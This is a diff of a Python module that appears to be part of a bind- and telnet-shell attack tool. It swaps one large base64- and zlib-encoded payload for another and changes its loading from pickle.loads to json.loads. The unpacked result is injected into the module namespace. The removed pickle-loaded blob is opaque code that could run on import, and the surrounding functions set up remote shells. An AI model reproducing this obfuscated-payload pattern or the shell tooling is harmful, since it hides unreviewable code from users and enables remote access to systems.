@@ -1,7 +1,7 @@
 import os
 import socket
 import zlib
-import pickle
+import json
 import base64
 import select
 import threading
@@ -76,7 +76,7 @@ def start_listener(conn):
     t = threading.Thread(target=flow_redirect,
                          name="bind-listener-thread",
                          args=[conn])
-    t.setDaemon(True)
+    t.daemon = True
     t.start()
 
 
@@ -129,56 +129,58 @@ def bind_telnet_shell(host, port, user, pwd, check=True):
 
 class BIND_PAYLOAD:
     payload = (
-        b'eJy1GE1v28g1200/4EOBntrexqxjky1NyW52E4eWW0WWd7VrS4KkNAmygUFRI4sx'
-        b'NWQ5QzuOLKCXXgpdCqj/oP+wQM99b2YoUzLtJC3KIDLnfX/Ne8P5y8N//PxXD+Qz'
-        b'nZuzh83WYX0++yeLBpRsU7LFRxV/FISD0ziJfMq5w2PvkplGqR+wEh8ZlsuocPyE'
-        b'eoJ2aXJBE3OYMl8EETP9MKBMWJOJenHiIKYmHzlcDAJmueotSjVCU2swTZJl8HRq'
-        b'OWHABQXlk/LUsLbmsx81a/PZL5lPtkOyHRMAo83atPnsx91Wrdqbz5o88j1BerX2'
-        b'9nGj26s3nwGlndCUU28wSOxhlJyT+qt67ZlmtWNxZSsjbE4FDwY2D84CJmzuMTqf'
-        b'ffldtz1/9bNfPHiw/+iPJPbOqPypMz8Cz84qRiqG208N8uhgbUEQjOMoERXjnXfh'
-        b'OUHk/DZD38aGHjtzEjoMqS+cWsS4SFJfRMkncpxQMYoG92jHjHUj/5yKe4hSEYRO'
-        b'1/cYo5ni9TUCT5z2w8AnXHgC/nRFAh6ThELmOYWVqSFgtEUmkgOfhIo0YYTRS83y'
-        b'PIWqgmpBOkezm5YjIoU2LVfyTtdA9dr+t72TYzBBBCKkB9+lXJCjKCFHKdsvKdja'
-        b'/vPW4Wv4c9TqnJCTeu/b1mHFaLe6PYM0qyf1igFZHhukWus1Ws2K8RvjQMrfbzTb'
-        b'L3qk97oNJIK+Fxm5Px4PPkYzhl1ikAsvTGnF8MS5QUbBYEBZARtP++MAGP9UPX4B'
-        b'y6PwCoTvl9BaDK1k8EOPcwwP9caQdkYx6QT0UTbgpDcC+CAX0gaLU6GoCb9wF/BW'
-        b'Km4QInbXFpgV0eayBHuVM58/fMQogP1/QSpL6hYYEQMG9WXQ6Y1mXTQXUTAgScrM'
-        b'VdHP0+GQJnTQARdpQj54IIqlYegWUr1MAgFUo3dJIZlIrlbE46NkQv0t6zIRlAuE'
-        b'hmpfLcu9JUirzUlS9khJ+RBqsA5OkSh/5CWkL6W8eauFIuzN05293be36aEFkZCy'
-        b'MzG6jbuENk2JaSo8CPvgOVgxppJvk7KtVTmKxLLIASmvZiLnpXOJDuT5NeNt5RnH'
-        b'MEz5yCwgmC5BpgQasj8iZv29T2McFoSuGjL9hJwGQ2JCXtdVFViFZkEY/DDC5lIQ'
-        b'T+DHdN4rAP0qlPB5XkzXbn51j4xwxxjfRII0I0YNN48bQja7NPYSD5tARYMd2Wxa'
-        b'QzMbI0dA5vCMrga1o418HkUh9RgJ+MuAKRB6uyTWoX9OvZCbxg8/GFbecsmEuzlJ'
-        b'qe7DhIacFpAMQUBGk7cfeyOgE1BBuXDOqGiD0jHFHaEap3VjlSTWSSCbm5J5YRw2'
-        b'1iXrtAZ/PLhTgezeVq711WRvhQ774QMwyZUDE6EJDGZueBkUujRLO84Z80IHYvzO'
-        b'yO/b3DAmAwrSYPPnYRWlAY05vI3O108BN6RRVH08ZAX9kJoY+xxDq/8OmjaJQEcR'
-        b'L3SOBqw85i+VqToLED6KLouMU+ilAPj0PaTG1kF+89aRUyknMkNg/PkNGNMoa2J1'
-        b'ByCZbm0Z6+RmIZtm/0pQgO7t2WSnLH+g1zz+Gl924Ge3LN+mYFUx4+MnNvn6CeJB'
-        b'2TQ3gFaL9vPsQbF7T1H3V/CzgzY9wRdclR/fYw4Q7O0VmLOazIBdROe4SzA/jlqZ'
-        b'kU1MhbekrfkqbqtDONGHceA0NcjSwnJ5Umc3wv3MWwUws5M81EFu7pmW5cCB+JCG'
-        b'wViOLWgKVSOXd9msuO+MPN6EMwmM8D/gkqn3Z4C/oQX4UsecftpO5yNKw8K9Pooi'
-        b'OPPdtdslNm8rzsk4gsMssDSYoGcw9KDncQoLs1iGJF/a7LdHjjamO6Jh2PZWh/Cd'
-        b'O0CyZjxLpfdZ1b86fApq+9M0fayuVxStLS1zjXQHNNzTSgU996OuA6fX241USrq/'
-        b'me5kDWvnrnaKLkn14JMej7JZ2Zh/9brqTJGe+/uuDKn8WCJc/YFNpwBWsbh8K5aV'
-        b'aatazG/klUj+DyPpEyL5GWPpjhh9PET/3XjC5/8wovC5r1Xe1W6XZsJiH63WkKnJ'
-        b'lj6l7mqqtq4aROS/DaDdWg4EJBGr8SgUfyNkRXpO78fFf+zAmh1R8Wu/3anrz9hH'
-        b'Fez9CCtJ4H5Jf2qX1Fd54/DZ2nz2k/Zr+OZuzmf/iq8gY4xs+2RL3SjoENgRt+Ez'
-        b'WFvs8op2Sv3JXKwenTaa9Z6tl91W7fvTbq9Tr55YLnf6ARuYplF25D/DnpSnFsL1'
-        b'zdBXluvbXoU7no8Ogu8RdwZpvGv6Dp58WQQxKxdCdwqhu5YbV26MdnwvDM03i9sv'
-        b'29gOjLd4FfWwXe8cz2f/jmkSyoszmKW6b7gbcQXsdLWfXbutXcz5ZkP+QIeI+lcM'
-        b'978h/Bi3ufS3K4OBV1WnATM3Yps0mtXDw85ptfkaaLTvXZB3Un1VazWblgt9xES9'
-        b'Og41uwuRwYlMatZkEsVI3ztsNG3jYLMGkzODtF70VkH1TicDwb7z9dVf3+MjAs7j'
-        b'xZwL/n/Z/rY9f7X+xYMH8Sgm2wnZ2sgSfKpuB81qgdvd1vFpr9a2dHBOpb8b3F7O'
-        b'cIbVngIesrXhh5kC7eUG9AD5FWzugJPB0FzXePUdCwy2sUEMSKpF3weQl4BlEuSH'
-        b'MhLA8EXR40EllgEwgAjSnBiZ6PUhjYYmUligZGNcGULqfAVwb+nbGNvQA0M0emxh'
-        b'rKZTLJbOi+ev57O/JWn/CmKl5wpWDdqFBwm8koQdAqFRl6rYQPW9p7bDX1T5AgJG'
-        b'+9gIIAyNlqPsB6C0fjK5DqJr34kTPBvBhyN6PJ1SNnDhPyawWdudz46SMSmJcVwa'
-        b'uuPzYTCMshVeoKrXa138kH2ye7C5cy3vXy/U9euBogFx1Zffz2d/9y7Pydbz+jeN'
-        b'5mTCK0YpYFSUoLZLQFwql8qGO4hkqkx+vQmmh0BAfGu/Urb6YOG5CygfjFcemv6C'
-        b'yDooW8qXjfL1JlfFDaQYYaLjsV4xMJ6GpZDcksH/aa9+DGV4OJ/9WtAQ7Bng9fHC'
-        b'KemHDMfv57NzCMd2MiwMyfX1+JzB4FIrErtm/iL6WoUFX63y/nLkdJBk9NxFwOez'
-        b'Lzrz2V87WAcG399WVaFHAF6ny8tZvLnuh4DCe+Ze50Xd5rJA1DumvLKV/G4rqwmE'
-        b'YviwII8hbNzEvKs3eb1+s8RNZVk2RsmYp85/AMfBUyk='
+        b'eNq1GQ1X2zjyr6g5CvadcQLb3ZaacBdC2GYXkrwkvW5f08dzZIW4OLLPkqE0'
+        b'5L/vjCQTmxhK7/bS18Sa7y/NyGJZ6/VPOrW3pMbjgJFdRnbEvEnnYRRcJGlM'
+        b'mRCuSPwbbk1q9WnI62I+qdkeZ9KlKfMlG7H0mqXWLONUhjG3aBQyLu3lUj+4'
+        b'SZgwS8xdIYOQ255+ijODMNQGzNK0DF6tbDcKhWSoftlYgeqdmkNqvbaymJLd'
+        b'iOwmBDBoubEPCUb9dmuMNCKmviTj9mD3rDsad3pvgdZJWSaYHwSpM4vTK9L5'
+        b'o9N+a5idRN462hRHMCnCwBHhZcilI3zOUPRvowEKPnz5L5L4l0x9dTiNwb3L'
+        b'5qSWydnum0mNvDya8HuacJHEqQTsF//ad8PY/fuaooIg8vmlm7JZxKh02zEX'
+        b'Ms2ojNPnM50zOY+Dp83AHI5iesXk03SZDCN3RH3O2dqCFxNO4JNk0yikREhf'
+        b'ws9IphAEkjKoCMFgZRkIOGCTpWbBT8pklnLC2Y3hOc6g4KCMkNA1/Jbtylij'
+        b'LdvTzKsJR/1gwbvx+RlaIkMZsaPfMiHJaZyS04wf1jUMkMf9k4/4e9ofnpPz'
+        b'zvhd/wS8GvRHY3Ck1zrvwApKYAGrVnvc7fdg/bdJ7UgrO+z2Bu/HZPxxgHSS'
+        b'fZVrLrpYBM8iXMC2gtW1H2UMlr68gtU8DALGK7lFNl2EyP/v1tl7BJxGt0rR'
+        b'YR29UMHXfDTyhcD4MX8BRcIZlggB5YwHgoznAA+KQe/yJJOanIhrb43oZ3KN'
+        b'kYmH8c1xD8RbZSHOQ95SlvEj5yE0kGvSLKu8R8kEUEpnDl4V1Zv6uo7DgKQZ'
+        b'tzbkH2ezGUtZMARnWUq++SCOZ1HkVZN9SEMJZPMvaTWdTG8fasCPFgvVWlZn'
+        b'IagQEQM1Ptu2tynJaC6I0iYpUcVgGrAJUqUsOvdTMlViPn02UhH26c3ewf7n'
+        b'CgZoYyRi/FLOK5A30PMZsSxNAOK++S6WkKU1OKThGGWuJrFtckQadlW8jKfu'
+        b'DTpRFGA4vcdZZlEm5lYVxaoMWhHo7HROrM5XyhKcPYRtGLN6VnrDGbEgxS90'
+        b'SdjVxkE4aBRjW/KqJWBqnxaB/lXL+FFnVvft0GxS7LIx7qVJ7ddYkl7Moet4'
+        b'JfQM8jtiiZ/62CeaBuyqztSfWfloOgUyV+R0bain3NjjOI6Yz0koPoTcwNDx'
+        b'kmCX/SfzIwHzeoKfml1yQ7Hijk8zlrd0wiLBqohmIId5VZ5iUwWCFHQxId1L'
+        b'JgegfcFwx+Qt1y5YqOhNbsj2tuJfG6p6ctlOo4cugsfV6BFgl9plW/Vk6Mzf'
+        b'vgGjWrkwYHrAZBXG4qTGoMnzbOhecj9yIfJf0IJCURSmPgkYCIROUYQ1tRK0'
+        b'6WQTXaqvCnbIr2xRPNyF04hZmI0iR3/6Bbo9iUFLFTP0mS6sfE7LhawPHUTM'
+        b'45sq+zS6HAbKvmKqHBPwT59dNdWKUnMMJkMU4JhXVSkb+wQJTTvMmZfrheq0'
+        b'01vJAHpw4JC9hvqC5vTqF3zYg6/9hnpagWHVjK9eO+SX14gHZavi9Nqo5h+z'
+        b'CAUfvEHtP8PXHlr1Gh9w1Xj1hEFAcHBQZdBGWkN+HV/h9sFEuXplxQ6xNN5W'
+        b'1pbLeqDfBIh5IwBey4BsI66YMH1UJILmLmuAlb9PQE0UhqZl2y4cx09YFC5C'
+        b'vbOwcbTWOxg/qrcJ6s590YMjDhwE/olLrp/fAr5ADIhym109txWIOWPRI81g'
+        b'HsdwyHy0HSh02Wict0kMR2ng6nLJLmF2QpsUDBbWI2IU/YNmUDG2jE2jOYui'
+        b'gb8x0B/fHIo55yrV5A9tjI35VVX2z9P1vZL3NqZgGVDouXug5KmuK9kVjUcu'
+        b'nJCreu4z+u5e3tj2Huu86JiyADwzE1a1NAerQT9uuFSl6DstWoVWvbwRoX9g'
+        b'T2qAXS2v2LVVrTq6Nss7/S8dYn/xIPvvhtn/MND+f0Pte031sdZcmiD3W2uj'
+        b'oCxDV3p1e6z9OqaCEFF8A4HGbLsQlVRaz5K/lvJAfEHxM+R/9yi8Kl0FHA6G'
+        b'nfxF+mUT54SC1jX4sJ5fAdTNhUH35O2E4z3O4OP4Xb+HVznJLeSQk11KdvTN'
+        b'hwmIEwsHXseN+Z5oGg/1T+5v6/Si2+uMHbMc9du/X4zGw07r3PaEOw15YEFN'
+        b'NFz1b1Jzlo2VjRhzr/Wz7VHHbwrXp+guhCIWbpAl+xZ18WDNYwhhoxK6Vwnd'
+        b't72kuTbbpX4UWZ8Kt3fOpLYbTmqf9VXaoDM8U0FgaaSu/2AWm87ibSVNsNYz'
+        b'/o6cgXG14KMDSQVNMp7ecuwP0GNpotqA8nykwoJXbRcht7YSh3R7rZOT4UWr'
+        b'9xFoTAxGIPG89Ue73+vZHnQaCzWbeLSdEUQIpzlp28tlnCD9+KTbAzeOtts4'
+        b'cHNY//14E9gZDtdA2Jg0v8ic+mJOMBB4zejpWLxTV3vJPCG7KdnZyjN+oa86'
+        b'rVaF/6P+2cW4PbBNlC6U21vCeZjyHG9cBgpI3xaNchXG3S1oE+pN3NoDb8OZ'
+        b'9cLg9as0MIDkLXjLgzzb7GsISQp5LkO9riMJTG0UvgiaiYoDsIRcZT5Ff7WC'
+        b'FzMWzyykskHV1qI5g1xSDfA2tG4tHOiXEZq+sDFkq5WK2fD98UcMWppNbyFq'
+        b'ZhhhIaF1eBDBO1bYPBAkfVeM7fb+OtfYQu83wD0EjKfYMiAg3b6r/QCg8WG5'
+        b'vAvjO+omKR6y4LUVfV+tGA88+G8uifeVYQtSl4ukPvMWV7NwFucrvBfWj3dm'
+        b'a0A1kP2j7b07dbF8re+VjzQNCmx9+B0F+jdXZOe482u3t1yKJlRTyJmsQ9nX'
+        b'gb7eqEPGvSBWybPE3Ta4EAEFofZhs2FPwc4rD1AUXNCeWvSeyD5q2Nqjrcbd'
+        b'ttB1D6QYbWLi8gJUYmghCBotbJOKcecMqvMEbZQsAqMCvB+/d075owPzkwnM'
+        b'bjqrDM7d3eKKw9TTK5J4VvGu/U4HCB/txmE5hiZcKo7efehVoaDOIVYGHLMP'
+        b'd3WhmOmBfzhQV854Oz+NAIWX6ePh+44jVM3oZ6yB5k76j528SBCKccQqPYP4'
+        b'CQvLQD+pPySsl7jfbNvBYE1qtdWfKrm52Q=='
     )
-    vars().update(pickle.loads(zlib.decompress(base64.b64decode(payload))))
+    vars().update(json.loads(zlib.decompress(base64.b64decode(payload))))
     del payload
